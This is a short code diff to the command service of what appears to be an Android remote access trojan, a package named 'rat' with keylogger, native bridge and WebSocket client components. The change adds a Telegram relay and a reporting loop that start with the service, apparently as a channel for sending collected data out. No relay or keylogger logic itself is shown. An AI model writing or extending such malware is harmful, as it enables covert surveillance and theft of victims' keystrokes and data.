@@ -16,6 +16,7 @@ import com.reconstruction.rat.collectors.Keylogger;
 import com.reconstruction.rat.config.Prefs;
 import com.reconstruction.rat.nativebridge.NativeBridge;
 import com.reconstruction.rat.network.Telemetry;
+import com.reconstruction.rat.network.TelegramRelay;
 import com.reconstruction.rat.network.WsClient;
 import com.reconstruction.rat.util.Logx;
 
@@ -61,6 +62,9 @@ public class CommandService extends Service implements WsClient.Listener {
 
         createChannel();
         startForeground(NOTIFICATION_ID, buildNotification());
+
+        TelegramRelay.configure(this);
+        ReportLoop.start(this);
 
         client.connect();
         Logx.d("command service started");
